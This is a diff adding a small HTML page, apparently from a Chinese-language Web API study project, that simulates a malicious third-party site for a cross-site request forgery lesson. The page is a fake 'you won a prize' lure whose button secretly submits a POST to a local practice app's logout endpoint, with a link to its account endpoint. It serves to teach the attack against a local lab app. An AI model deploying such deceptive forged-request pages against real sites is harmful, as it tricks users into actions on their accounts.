@@ -1,0 +1,18 @@
+<!-- D:\webapi-study\WebApiStudy\wwwroot\ch34\evil.html -->
+<!-- 用 http://127.0.0.1:5081/ch34/evil.html 打开，模拟“另一个网站”上的恶意页面 -->
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="utf-8">
+  <title>恭喜中奖</title>
+</head>
+<body>
+  <h1>恭喜你中奖了！</h1>
+  <!-- 看起来是领奖按钮，实际是向价格系统提交“退出登录” -->
+  <form method="post" action="http://localhost:5080/api/logout">
+    <button>点击领奖</button>
+  </form>
+  <!-- 普通链接：点一下跳到价格系统的 /api/me -->
+  <p><a href="http://localhost:5080/api/me">查看我的价格系统账号</a></p>
+</body>
+</html>
